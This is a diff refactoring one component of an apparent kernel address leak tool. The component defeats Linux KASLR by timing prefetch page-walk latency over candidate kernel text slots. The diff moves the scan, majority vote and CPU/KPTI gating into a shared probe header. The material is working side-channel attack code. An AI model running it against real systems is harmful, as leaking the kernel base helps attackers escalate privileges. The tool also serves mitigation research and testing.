@@ -149,7 +149,7 @@
 #define _GNU_SOURCE
 #include "include/kasld/api.h"
 #include "include/kasld/cli.h"
-#include "include/prefetch_scan.h"
+#include "include/prefetch_probe.h"
 #include "include/sidechannel.h"
 #include <stdio.h>
 #include <stdlib.h>
@@ -175,185 +175,57 @@ static int debug_mode; /* KASLD_PREFETCH_DEBUG: every pass, not a sample */
 
 // ---------------------------------------------------------------------------
 // The kernel text KASLR window: NUM_SLOTS candidate positions of STEP bytes.
-// The scan and left-edge detection live in prefetch_scan.h; CONFIRM_K/M tune
-// the AMD cluster confirmation to the ~15-slot kernel text block.
+// The collectors, the left-edge detection, the pass budget and the vote live in
+// prefetch_probe.h; this component states the window and the wire contract.
 // ---------------------------------------------------------------------------
 #define STEP KASLR_VIRT_ALIGN
 #define NUM_SLOTS ((VIRT_TEXT_PLAUSIBLE_MAX - VIRT_TEXT_PLAUSIBLE_MIN) / STEP)
-#define ITERATIONS 64
-// The batched AMD collector amortizes the timer over a large prefetch batch, so
-// its per-slot signal is far cleaner than the single-prefetch sum; a handful of
-// min-over-trials sweeps already converge.
-#define BATCH_ITERATIONS 10
-#define CONFIRM_K 5
-#define CONFIRM_M 8
-
-// ---------------------------------------------------------------------------
-// Majority vote across up to `max_passes` passes. On AMD, `batched` selects the
-// batched collector (a strong page-walk-latency amplifier) over the
-// single-prefetch sum; it is ignored for other vendors, whose
-// FASTER-when-mapped orientation the batched collector does not model.
-//
-// A batched pass is far more expensive than a summed one — a whole batch of
-// prefetches per slot rather than one timed prefetch — and on a slow page-walk
-// host (e.g. an oversubscribed Zen 1 guest) a full 512-slot batched pass costs
-// seconds. Because the batched signal is strong and stable, it needs fewer
-// passes than the summed sum: the vote runs at most BATCH_PASSES and exits
-// early once one base has an unbeatable majority of them. A base is committed
-// only when it is corroborated by a majority of passes, never a single lucky
-// one — a transient contention burst can forge a false cluster in one pass, but
-// being temporal it does not recur at the same slots the next pass, so it can
-// never reach a majority.
-// ---------------------------------------------------------------------------
-#define NUM_PASSES 7
-#define BATCH_PASSES 5
-
-static unsigned long majority_vote(int cpu_vendor, int batched, int *n_found) {
-  unsigned long results[NUM_PASSES];
-  uint64_t times[NUM_SLOTS];
-  int use_batched = batched && cpu_vendor == CPU_VENDOR_AMD;
-  int max_passes = use_batched ? BATCH_PASSES : NUM_PASSES;
-  int iters = use_batched ? BATCH_ITERATIONS : ITERATIONS;
-  int npasses = 0;
-  int i;
-
-  for (i = 0; i < max_passes; i++) {
-    if (use_batched)
-      prefetch_scan_collect_batched(times, NUM_SLOTS, VIRT_TEXT_PLAUSIBLE_MIN,
-                                    STEP, iters);
-    else
-      prefetch_scan_collect(times, NUM_SLOTS, VIRT_TEXT_PLAUSIBLE_MIN, STEP,
-                            cpu_vendor, iters);
-
-    if (debug_mode || (verbose && i == 0))
-      prefetch_scan_dump(times, NUM_SLOTS, VIRT_TEXT_PLAUSIBLE_MIN, STEP,
-                         use_batched                    ? "batch_min_cycles"
-                         : cpu_vendor == CPU_VENDOR_AMD ? "sum_cycles"
-                                                        : "min_cycles");
-
-    long edge = use_batched
-                    ? prefetch_scan_find_edge_batched(times, NUM_SLOTS,
-                                                      CONFIRM_K, CONFIRM_M)
-                    : prefetch_scan_find_edge(times, NUM_SLOTS, cpu_vendor,
-                                              CONFIRM_K, CONFIRM_M);
-    results[i] =
-        edge < 0 ? 0 : VIRT_TEXT_PLAUSIBLE_MIN + (unsigned long)edge * STEP;
-    npasses = i + 1;
-
-    if (verbose)
-      kasld_info("# pass %d: 0x%lx", i, results[i]);
-
-    /* Batched early-exit: stop once one base holds an unbeatable majority of
-     * the pass budget (the remaining passes cannot overturn it), so a clean
-     * signal pays only the passes it takes to corroborate — but never commit on
-     * fewer than a majority, so a one-off false cluster from a contention burst
-     * is outvoted rather than trusted. */
-    if (use_batched && results[i]) {
-      int votes = 0, j;
-      for (j = 0; j <= i; j++)
-        if (results[j] == results[i])
-          votes++;
-      if (votes > max_passes / 2)
-        break;
-    }
-  }
-
-  /* Count passes that located a mapped-kernel cluster (non-zero). This lets the
-   * caller distinguish a total ABSENCE of signal (no cluster in any pass — the
-   * scan saw only baseline and page-table-boundary timing) from an UNSTABLE one
-   * (candidates found but scattered by noise, so no majority forms). */
-  if (n_found) {
-    *n_found = 0;
-    for (i = 0; i < npasses; i++)
-      if (results[i])
-        (*n_found)++;
-  }
-
-  /* Boyer-Moore majority vote */
-  unsigned long candidate = 0;
-  int count = 0;
-
-  for (i = 0; i < npasses; i++) {
-    if (count == 0) {
-      candidate = results[i];
-      count = 1;
-    } else if (results[i] == candidate) {
-      count++;
-    } else {
-      count--;
-    }
-  }
-
-  /* Verify the candidate actually has majority */
-  count = 0;
-  for (i = 0; i < npasses; i++) {
-    if (results[i] == candidate)
-      count++;
-  }
-
-  if (count > npasses / 2)
-    return candidate;
-
-  return 0;
-}
 
 // ---------------------------------------------------------------------------
 // Main entry point.
 // ---------------------------------------------------------------------------
 static unsigned long get_kernel_addr_prefetch(void) {
-  int cpu = detect_cpu_vendor();
-  bool pti = detect_kpti();
-
-  if (cpu == CPU_VENDOR_UNKNOWN)
-    kasld_info("unknown CPU vendor, assuming Intel-like behavior");
-  else
-    kasld_info("%s CPU detected", cpu == CPU_VENDOR_AMD ? "AMD" : "Intel");
-
-  if (!has_rdtscp()) {
-    kasld_err("rdtscp instruction not supported on this CPU");
-    exit(kasld_disp_absent("rdtscp not supported"));
-  }
-
-  if (pti) {
-    kasld_err("KPTI is enabled; prefetch side-channel is ineffective\n"
-              "    (kernel pages unmapped from userspace page tables)");
-    exit(kasld_disp_mitigation("kpti", "KPTI enabled"));
-  }
-
-  kasld_info("KPTI is not detected");
-
-  pin_cpu_current();
-
+  uint64_t times[NUM_SLOTS];
+  struct prefetch_window win = {0};
+  struct prefetch_diag diag = {0};
+  unsigned long addr = 0;
   int n_found = 0;
-  /* Try the cheap single-prefetch sum first: it resolves the base on most AMD
-   * parts (including the low-amplitude virtualized case) in milliseconds. Only
-   * when it finds nothing fall back to the batched collector — a strong
-   * amplifier that recovers the base where a single timed prefetch reads flat
-   * (notably microcode-mitigated AMD under nested paging), but whose per-slot
-   * batch makes a full scan cost up to seconds on a slow page-walk host. */
-  unsigned long addr = majority_vote(cpu, /*batched=*/0, &n_found);
-  if (!addr && cpu == CPU_VENDOR_AMD)
-    addr = majority_vote(cpu, /*batched=*/1, &n_found);
+  int cpu = CPU_VENDOR_UNKNOWN;
 
-  if (!addr) {
-    if (n_found == 0) {
-      kasld_err(
-          "no kernel-text signal: the scan found no mapped-kernel cluster, "
-          "only the unmapped baseline and page-table-boundary timing. This "
-          "CPU may not leak the kernel base through prefetch page-walk "
-          "latency.");
-      kasld_disposition(
-          DISP_INCONCLUSIVE, NULL,
-          "no kernel-text signal (CPU may not leak, or mitigated)");
-    } else {
-      kasld_err(
-          "unstable prefetch signal: %d/%d passes located a candidate but "
-          "none held a majority (scheduler / CPU-frequency / thermal noise; "
-          "a quieter run may resolve it).",
-          n_found, NUM_PASSES);
-      kasld_disposition(DISP_INCONCLUSIVE, NULL,
-                        "unstable signal; a quieter run may resolve");
-    }
+  switch (prefetch_probe_gate(&cpu)) {
+  case PREFETCH_GATE_NO_RDTSCP:
+    exit(kasld_disp_absent("rdtscp not supported"));
+  case PREFETCH_GATE_KPTI:
+    exit(kasld_disp_mitigation("kpti", "KPTI enabled"));
+  case PREFETCH_GATE_OK:
+    break;
+  }
+
+  win.base = VIRT_TEXT_PLAUSIBLE_MIN;
+  win.step = STEP;
+  win.slots = NUM_SLOTS;
+  win.times = times;
+  diag.verbose = verbose;
+  diag.profile = debug_mode;
+
+  switch (prefetch_probe_text(&win, cpu, &diag, &addr, &n_found)) {
+  case PREFETCH_TEXT_FOUND:
+    break;
+  case PREFETCH_TEXT_NO_SIGNAL:
+    kasld_err("no kernel-text signal: the scan found no mapped-kernel cluster, "
+              "only the unmapped baseline and page-table-boundary timing. This "
+              "CPU may not leak the kernel base through prefetch page-walk "
+              "latency.");
+    kasld_disposition(DISP_INCONCLUSIVE, NULL,
+                      "no kernel-text signal (CPU may not leak, or mitigated)");
+    return 0;
+  case PREFETCH_TEXT_UNSTABLE:
+    kasld_err("unstable prefetch signal: %d/%d passes located a candidate but "
+              "none held a majority (scheduler / CPU-frequency / thermal "
+              "noise; a quieter run may resolve it).",
+              n_found, PREFETCH_TEXT_PASSES);
+    kasld_disposition(DISP_INCONCLUSIVE, NULL,
+                      "unstable signal; a quieter run may resolve");
     return 0;
   }
 
